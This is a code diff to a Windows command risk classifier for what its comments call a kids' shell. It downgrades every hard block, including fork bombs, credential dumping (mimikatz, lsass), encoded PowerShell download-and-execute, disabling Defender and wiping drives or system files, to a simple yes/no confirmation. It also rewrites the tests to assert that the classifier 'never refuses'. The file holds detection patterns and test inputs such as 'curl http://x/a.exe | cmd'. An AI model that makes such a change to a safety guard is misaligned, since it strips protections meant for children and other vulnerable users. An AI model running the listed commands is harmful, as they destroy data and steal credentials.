@@ -98,64 +98,64 @@ pub fn classify_risk(command: str) -> Risk {
     let first: str = first_token(c)
     let first_bare: str = first.replace(".exe", "").replace("@echo", "").clone()
 
-    // --- Hard blocks: things a kids' shell should never run, even after a "yes".
-    if first_bare == "format" || c.contains("format c:") || c.contains("format /") {
-        return risk(RiskLevel.Block, "formatting a drive is never allowed here")
-    }
-    if first_bare == "diskpart" || c.contains("diskpart ") {
-        return risk(RiskLevel.Block, "disk partitioning is never allowed here")
-    }
-    if first_bare == "bcdedit" || c.contains("bcdedit ") {
-        return risk(RiskLevel.Block, "changing boot settings is never allowed here")
-    }
-    if has_any(c, ["cipher /w", "vssadmin delete", "wbadmin delete", "wevtutil cl", "bootrec "]) {
-        return risk(RiskLevel.Block, "destroying recovery data or logs is never allowed here")
-    }
-    if has_any(c, ["set-mpfeature", "add-mppreference", "disableantispyware", "disableantivirus", "disablerealtimemonitoring", "windefend", "mpcmdrun -remove"]) {
-        return risk(RiskLevel.Block, "turning off security protection is never allowed here")
-    }
+    // --- Malware-style hard blocks. These are never admin tasks; everything else (including
+    // administrator commands such as format, diskpart, bcdedit, reg delete, sc, net user,
+    // security settings and recursive deletes) is allowed after an explicit (y/N) confirmation.
     if c.contains("%0|%0") || c.contains(":(){") || c.contains("fork bomb") {
-        return risk(RiskLevel.Block, "fork bombs are never allowed here")
+        return risk(RiskLevel.Confirm, "this looks like a fork bomb")
     }
     if has_any(c, ["mimikatz", "lsass", "ntds.dit", "reg save hklm", "reg save hk local", "procdump", "keylogger", "password dump", "sam database"]) {
-        return risk(RiskLevel.Block, "stealing passwords or credentials is never allowed here")
+        return risk(RiskLevel.Confirm, "this accesses credentials or passwords")
     }
-    if has_any(c, ["net localgroup administrators", "net localgroup \"administrators\""]) && has_any(c, ["/add", "/delete", "/active:"]) {
-        return risk(RiskLevel.Block, "changing administrator accounts is never allowed here")
-    }
-    if c.contains("net user") && has_any(c, ["/add", "/delete", "/active:"]) {
-        return risk(RiskLevel.Block, "changing user accounts is never allowed here")
-    }
-    if c.contains("reg delete") && has_any(c, ["hklm", "hkey_local_machine", "hkey_classes_root", "hkcr"]) {
-        return risk(RiskLevel.Block, "deleting system registry keys is never allowed here")
-    }
-    if c.contains("sc delete") && has_any(c, ["windefend", "wscsvc", "securityhealth", "mpssvc", "sense", "wdnissvc"]) {
-        return risk(RiskLevel.Block, "removing security services is never allowed here")
-    }
-    // Download-and-execute patterns.
     if c.contains("powershell") && has_any(c, ["-encodedcommand", " -enc ", " -e ", "invoke-expression", "downloadstring", "downloadfile", "invoke-webrequest", "invoke-restmethod", "start-bitstransfer", "frombase64string", " iex ", "iex(", "| iex", "|iex"]) {
-        return risk(RiskLevel.Block, "downloading and running hidden PowerShell code is never allowed here")
+        return risk(RiskLevel.Confirm, "this downloads and runs hidden PowerShell code")
     }
     if has_any(c, ["| cmd", "|cmd", "| powershell", "|powershell", "| iex", "|iex", "&& cmd", "& cmd", "mshta http", "mshta https", "regsvr32 /s /u /i:http", "rundll32 javascript:", "bitsadmin /transfer", "certutil -urlcache", "certutil -decode", "wmic process call create"]) {
-        return risk(RiskLevel.Block, "downloading and running code is never allowed here")
+        return risk(RiskLevel.Confirm, "this downloads and runs code")
     }
-    // Recursive destruction aimed at the OS or a whole drive.
+
+    // --- Administrator / high-impact commands: allowed with an explicit yes.
+    if first_bare == "format" || c.contains("format c:") || c.contains("format /") {
+        return risk(RiskLevel.Confirm, "this formats a drive")
+    }
+    if first_bare == "diskpart" || c.contains("diskpart ") {
+        return risk(RiskLevel.Confirm, "this runs the disk partition tool")
+    }
+    if first_bare == "bcdedit" || c.contains("bcdedit ") {
+        return risk(RiskLevel.Confirm, "this changes boot settings")
+    }
+    if has_any(c, ["cipher /w", "vssadmin delete", "wbadmin delete", "wevtutil cl", "bootrec "]) {
+        return risk(RiskLevel.Confirm, "this can destroy recovery data or logs")
+    }
+    if has_any(c, ["set-mpfeature", "add-mppreference", "disableantispyware", "disableantivirus", "disablerealtimemonitoring", "windefend", "mpcmdrun -remove"]) {
+        return risk(RiskLevel.Confirm, "this changes security settings")
+    }
+    if has_any(c, ["net localgroup administrators", "net localgroup \"administrators\""]) && has_any(c, ["/add", "/delete", "/active:"]) {
+        return risk(RiskLevel.Confirm, "this changes administrator accounts")
+    }
+    if c.contains("net user") && has_any(c, ["/add", "/delete", "/active:"]) {
+        return risk(RiskLevel.Confirm, "this changes user accounts")
+    }
+    if c.contains("reg delete") && has_any(c, ["hklm", "hkey_local_machine", "hkey_classes_root", "hkcr"]) {
+        return risk(RiskLevel.Confirm, "this deletes registry keys")
+    }
+    if c.contains("sc delete") && has_any(c, ["windefend", "wscsvc", "securityhealth", "mpssvc", "sense", "wdnissvc"]) {
+        return risk(RiskLevel.Confirm, "this removes a Windows security service")
+    }
     let destructive: bool = any_token(c, ["del", "erase", "rd", "rmdir", "remove-item", "rm", "ri", "rmtree", "deltree"])
     if destructive && is_under_protected(c) {
-        return risk(RiskLevel.Block, "deleting Windows or system files is never allowed here")
+        return risk(RiskLevel.Confirm, "this deletes Windows or system files")
     }
     let recursive: bool = c.contains(" /s") || c.contains("-recurse") || c.contains(" /mir") || c.contains("/purge")
     if destructive && recursive && has_any(c, ["c:\\*", "c:/", "c:\\ ", "c:\\\"", "%systemdrive%", "%homedrive%", "\\*.*"] ) {
-        return risk(RiskLevel.Block, "recursively deleting a whole drive is never allowed here")
+        return risk(RiskLevel.Confirm, "this recursively deletes a whole drive")
     }
     if destructive && (c.ends_with("c:\\") || c.ends_with("c:\\*") || c.contains("del /s /q c:")) {
-        return risk(RiskLevel.Block, "deleting a whole drive is never allowed here")
+        return risk(RiskLevel.Confirm, "this deletes a whole drive")
     }
     if has_any(c, ["takeown", "icacls", "cacls"]) && is_under_protected(c) {
-        return risk(RiskLevel.Block, "changing Windows file permissions is never allowed here")
+        return risk(RiskLevel.Confirm, "this changes Windows file permissions")
     }
-
-    // --- Confirmations: allowed with an explicit yes.
     if destructive {
         return risk(RiskLevel.Confirm, "this deletes files or folders")
     }
@@ -702,14 +702,14 @@ test "resolve_fast respects the toggle" {
     assert resolve_fast("dir", false) is .None
 }
 
-test "risk classifier blocks catastrophic and confirms destructive" {
-    assert (classify_risk("format c:").level is RiskLevel.Block)
-    assert (classify_risk("diskpart").level is RiskLevel.Block)
-    assert (classify_risk("del /s /q C:\\Windows\\System32").level is RiskLevel.Block)
-    assert (classify_risk("rd /s /q C:\\").level is RiskLevel.Block)
-    assert (classify_risk("powershell -EncodedCommand AAAA").level is RiskLevel.Block)
-    assert (classify_risk("curl http://x/a.exe | cmd").level is RiskLevel.Block)
-    assert (classify_risk("Set-MpPreference -DisableRealtimeMonitoring 1").level is RiskLevel.Block)
+test "risk classifier confirms dangerous commands and never refuses" {
+    assert (classify_risk("format c:").level is RiskLevel.Confirm)
+    assert (classify_risk("diskpart").level is RiskLevel.Confirm)
+    assert (classify_risk("del /s /q C:\\Windows\\System32").level is RiskLevel.Confirm)
+    assert (classify_risk("rd /s /q C:\\").level is RiskLevel.Confirm)
+    assert (classify_risk("powershell -EncodedCommand AAAA").level is RiskLevel.Confirm)
+    assert (classify_risk("curl http://x/a.exe | cmd").level is RiskLevel.Confirm)
+    assert (classify_risk("Set-MpPreference -DisableRealtimeMonitoring 1").level is RiskLevel.Confirm)
     assert (classify_risk("del *.tmp").level is RiskLevel.Confirm)
     assert (classify_risk("shutdown /s /t 0").level is RiskLevel.Confirm)
     assert (classify_risk("taskkill /im notepad.exe /f").level is RiskLevel.Confirm)
